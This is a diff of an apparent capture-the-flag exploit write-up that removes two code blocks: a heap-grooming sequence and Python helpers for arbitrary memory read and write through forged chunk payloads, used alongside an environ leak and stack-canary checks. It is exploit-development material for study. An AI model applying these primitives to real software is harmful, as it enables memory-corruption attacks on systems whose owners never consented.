@@ -81,12 +81,6 @@ read_got = pie + 0x3fb8
 ### Step 5: Verify arbitrary write.
 The exploit temporarily changed `optind` to `0x13371337`, read it back, and restored the original value:
 
-```python
-forge(1, b"A")
-discard(0)
-forge(16, p64(0) + p64(48))
-```
-
 *Output (Step Output):*
 ```text
 [*] Stage 4: Testing arbitrary write
@@ -97,20 +91,6 @@ forge(16, p64(0) + p64(48))
 
 ### Step 6: Find and validate the main stack frame.
 The script used `environ`, scanned for the saved `main` return context, and validated the canary and libc return address. Example output:
-
-```python
-def readmem(addr, size=48):
-    assert 1 <= size <= 48
-    payload = p64(0) + p64(size) + p64(addr) + p64(0) + b"\x00" * 16
-    reforge(0, payload)
-    return inspect(1, size)
-
-def writemem(addr, data):
-    assert 1 <= len(data) <= 48
-    payload = p64(0) + p64(len(data)) + p64(addr) + p64(0) + b"\x00" * 16
-    reforge(0, payload)
-    reforge(1, data)
-```
 
 *Output (Step Output):*
 ```text
